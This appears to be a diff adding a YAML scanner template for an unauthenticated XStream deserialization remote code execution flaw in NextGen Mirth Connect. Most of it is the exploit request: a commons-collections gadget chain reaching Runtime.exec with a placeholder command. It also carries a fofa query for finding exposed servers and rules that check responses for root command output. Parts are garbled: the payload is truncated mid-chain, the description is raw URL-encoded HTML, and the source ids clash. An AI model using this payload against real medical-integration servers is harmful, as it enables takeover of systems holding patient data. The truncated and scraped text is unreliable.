@@ -1,0 +1,169 @@
+Id:
+VulnIde: 'vuln-Tss-5123'
+Name: 'NextGenMirthConnectXStream反序列化远程代码执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/api/users'
+    Headers: |-
+      X-Requested-With: OpenAPI
+      Content-Type: application/xml
+    PostData: |-
+      <sorted-set>
+      <string>abcd</string>
+      <dynamic-proxy>
+      <interface>java.lang.Comparable</interface>
+      <handler class="org.apache.commons.lang3.event.EventUtils$EventBindingInvocationHandler">
+      <target class="org.apache.commons.collections4.functors.ChainedTransformer">
+      <iTransformers>
+      <org.apache.commons.collections4.functors.ConstantTransformer>
+      <iConstant class="java-class">java.lang.Runtime</iConstant>
+      </org.apache.commons.collections4.functors.ConstantTransformer>
+      <org.apache.commons.collections4.functors.InvokerTransformer>
+      <iMethodName>getMethod</iMethodName>
+      <iParamTypes>
+      <java-class>java.lang.String</java-class>
+      <java-class>[Ljava.lang.Class;</java-class>
+      </iParamTypes>
+      <iArgs>
+      <string>getRuntime</string>
+      <java-class-array/>
+      </iArgs>
+      </org.apache.commons.collections4.functors.InvokerTransformer>
+      <org.apache.commons.collections4.functors.InvokerTransformer>
+      <iMethodName>invoke</iMethodName>
+      <iParamTypes>
+      <java-class>java.lang.Object</java-class>
+      <java-class>[Ljava.lang.Object;</java-class>
+      </iParamTypes>
+      <iArgs>
+      <null/>
+      <object-array/>
+      </iArgs>
+      </org.apache.commons.collections4.functors.InvokerTransformer>
+      <org.apache.commons.collections4.functors.InvokerTransformer>
+      <iMethodName>exec</iMethodName>
+      <iParamTypes>
+      <java-class>java.lang.String</java-class>
+      </iParamTypes>
+      <iArgs>
+      <string>执行的命令</string>
+      </iArgs>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】NextGenMirthConnectXStream反序列化远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ENextGen Mirth Connect XStream反序列化远程代码执行漏洞%3C/h1%3E
+  %3Cp%3ENextGen Mirth Connect是是美国NextGen公司的一个医疗集成引擎，主要用于医疗领域的系统集成和数据交换，支持多种协议和标准。%3C/p%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3ENextGen Mirth Connect XStream反序列化远程代码执行漏洞(CVE-2023-43208)，未经身份验证的远程攻击者可利用此漏洞写入后门文件，执行任意命令，导致服务器被控。%3C/p%3E
+  %3Ch3%3E漏洞复现%3C/h3%3E
+  %3Cp%3E1、fofa%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle="Mirth Connect Administrator"
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528487403861.png" alt="image"%3E%3Cbr%3E
+  2、隐患url，验证如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/users HTTP/1.1
+  Host: your-ip
+  X-Requested-With: OpenAPI
+  Content-Type: application/xml
+  <sorted-set>
+   <string>abcd</string>
+   <dynamic-proxy>
+   <interface>java.lang.Comparable</interface>
+   <handler class="org.apache.commons.lang3.event.EventUtils$EventBindingInvocationHandler">
+   <target class="org.apache.commons.collections4.functors.ChainedTransformer">
+   <iTransformers>
+   <org.apache.commons.collections4.functors.ConstantTransformer>
+   <iConstant class="java-class">java.lang.Runtime</iConstant>
+   </org.apache.commons.collections4.functors.ConstantTransformer>
+   <org.apache.commons.collections4.functors.InvokerTr
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7260）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107260
+  https://www.yuque.com/lemonlove7/wiki/pxeeycbtu9gl6cgu
+  https://www.yuque.com/lemonlove7/wiki/pxeeycbtu9gl6cgu%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718528487403861.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: NextGenMirthConnectXStream反序列化远程代码执行漏洞
+    Description: |
+      【语料描述】NextGenMirthConnectXStream反序列化远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ENextGen Mirth Connect XStream反序列化远程代码执行漏洞%3C/h1%3E
+      %3Cp%3ENextGen Mirth Connect是是美国NextGen公司的一个医疗集成引擎，主要用于医疗领域的系统集成和数据交换，支持多种协议和标准。%3C/p%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3ENextGen Mirth Connect XStream反序列化远程代码执行漏洞(CVE-2023-43208)，未经身份验证的远程攻击者可利用此漏洞写入后门文件，执行任意命令，导致服务器被控。%3C/p%3E
+      %3Ch3%3E漏洞复现%3C/h3%3E
+      %3Cp%3E1、fofa%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle="Mirth Connect Administrator"
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528487403861.png" alt="image"%3E%3Cbr%3E
+      2、隐患url，验证如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/users HTTP/1.1
+      Host: your-ip
+      X-Requested-With: OpenAPI
+      Content-Type: application/xml
+      <sorted-set>
+       <string>abcd</string>
+       <dynamic-proxy>
+       <interface>java.lang.Comparable</interface>
+       <handler class="org.apache.commons.lang3.event.EventUtils$EventBindingInvocationHandler">
+       <target class="org.apache.commons.collections4.functors.ChainedTransformer">
+       <iTransformers>
+       <org.apache.commons.collections4.functors.ConstantTransformer>
+       <iConstant class="java-class">java.lang.Runtime</iConstant>
+       </org.apache.commons.collections4.functors.ConstantTransformer>
+       <org.apache.commons.collections4.functors.InvokerTr
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7260）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7260)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7260). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
